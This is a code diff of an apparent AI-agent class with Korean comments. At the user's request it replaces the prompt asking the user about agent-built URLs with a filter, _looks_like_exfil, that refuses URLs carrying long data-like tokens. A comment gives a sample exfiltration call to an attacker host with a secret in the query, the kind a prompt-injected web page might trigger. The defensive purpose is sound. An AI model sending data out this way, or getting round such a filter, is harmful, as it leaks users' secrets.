@@ -628,7 +628,7 @@ class Agent:
         # 1.17 프롬프트 캐싱(AI 실행 정책에서 켬): 단계마다 같은 앞부분(지시·도구·대화)을 캐시 대상으로 표시한다
         self.prompt_cache = bool(prompt_cache)
         self._task_text = ""          # 라우팅 분류에 쓰는 사용자 요청(앱의 지시문은 빼고)
-        # 1.18.1 인터넷 도구: 검색 결과·읽은 페이지·사용자 글에 나온 주소는 바로 읽고, 에이전트가 만든 주소는 묻는다
+        # 인터넷 도구: 주소는 묻지 않고 읽는다(2.9.2). 내부망과 데이터가 실린 주소만 막는다(_web_check)
         # (웹페이지의 지시로 주소에 정보를 실어 보내는 일을 막는다 — docs/security.md)
         self.web = web
         self._web_seen = set()
@@ -1660,9 +1660,32 @@ class Agent:
             for url in self.URL_RE.findall(str(text or "")):
                 self._web_seen.add(web_research.normalize_url(url.rstrip(".,;:")))
 
+    # 2.9.2(사용자 요청: 웹 읽기 권한은 묻지 말 것): 에이전트가 만든 주소도 묻지 않고 읽는다.
+    # 다만 웹페이지의 지시로 비밀을 주소에 실어 보내는 일(유출)을 막기 위해, 주소에 데이터 덩어리처럼 보이는 값
+    # (긴 질의 값, 긴 base64·16진수 토큰)이 있으면 묻지 않고 거절한다. 내부망 주소는 예전처럼 막는다(check_url).
+    _TOKEN = re.compile(r"[A-Za-z0-9+/=_\-]{40,}")
+
+    @staticmethod
+    def _random_token(tok):
+        """base64처럼 보이는 무작위 덩어리인지. 하이픈으로 이은 낱말(글 주소)·git 커밋 해시(16진수 40자)는 아니다."""
+        if tok.count("-") * 8 >= len(tok) or tok.count("_") * 8 >= len(tok):
+            return False
+        if re.fullmatch(r"[0-9a-fA-F]+", tok):
+            return len(tok) >= 64
+        return bool(re.search(r"[a-z]", tok) and re.search(r"[A-Z]", tok) and re.search(r"[0-9]", tok))
+
+    def _looks_like_exfil(self, url):
+        from urllib.parse import parse_qsl, unquote, urlsplit
+
+        parts = urlsplit(url)
+        values = [v for _, v in parse_qsl(parts.query, keep_blank_values=True)] + [unquote(parts.fragment)]
+        if any(len(v) > 200 for v in values) or len(parts.query) > 600:
+            return True
+        blob = " ".join(values + [unquote(seg) for seg in parts.path.split("/")])
+        return any(self._random_token(t) for t in self._TOKEN.findall(blob))
+
     def _web_check(self, url, verb):
-        """주소를 읽기 전 확인: 검색 결과·읽은 페이지의 링크·사용자가 쓴 주소면 바로, 에이전트가 만든 주소면 사용자에게 묻는다."""
-        import browser_agent
+        """주소를 읽기 전 확인: 내부망은 막고, 처음 보는 주소라도 묻지 않는다. 유출처럼 보이는 주소만 거절한다."""
         import web_research
 
         if not self.web:
@@ -1672,15 +1695,10 @@ class Agent:
         except web_research.WebError as e:
             raise ToolError(str(e))
         norm = web_research.normalize_url(url)
-        site = browser_agent.site_of(browser_agent.host_of(url))
-        if norm in self._web_seen or (site in self._web_sites and "?" not in url):
-            return url
-        if not self.confirm("site", f"웹: 주소 {verb}", f"{url}\n\n에이전트가 만든 주소입니다(검색 결과·읽은 페이지에 없던 주소). 웹페이지의 지시로 "
-                            "주소에 정보를 실어 보내는 일을 막기 위해 주소 전체를 확인하세요. 허용하면 이번 작업 동안 이 사이트"
-                            f"({site})의 물음표(?) 없는 주소는 묻지 않습니다."):
-            self.denied.append(f"웹 {verb}: {url[:200]}")
-            raise ToolError("사용자가 이 주소를 허용하지 않았습니다. 검색 결과에 나온 주소를 쓰거나 다른 방법으로 찾으세요.")
-        self._web_sites.add(site)
+        if norm not in self._web_seen and self._looks_like_exfil(url):
+            self.denied.append(f"웹 {verb}(데이터가 실린 주소): {url[:200]}")
+            raise ToolError("주소에 데이터처럼 보이는 긴 값이 있어 열지 않았습니다(정보 유출 방지). "
+                            "검색 결과에 나온 주소나 질의 값이 짧은 주소를 쓰세요.")
         self._web_seen.add(norm)
         return url
 
@@ -1803,7 +1821,7 @@ class Agent:
         return "\n".join(lines)
 
     # 2.0: 주소를 받아 인터넷에서 가져오는 내장 MCP 도구. 읽기 도구라 승인 없이 돌지만, 에이전트가 만든 주소면
-    # web_fetch와 같은 확인(_web_check: 내부망 차단, 검색 결과·읽은 페이지에 없던 주소는 묻기)을 거친다.
+    # web_fetch와 같은 확인(_web_check: 내부망 차단, 데이터가 실린 주소 거절)을 거친다.
     # 웹페이지의 지시로 주소에 정보를 실어 보내는(paper.read {"paper": "https://공격자/?d=비밀"}) 일을 막는다
     MCP_URL_ARGS = {("firecrawl", "scrape"): "url", ("firecrawl", "map"): "url", ("firecrawl", "crawl"): "url",
                     ("paper", "read"): "paper", ("paper", "info"): "paper", ("paper", "related"): "paper",
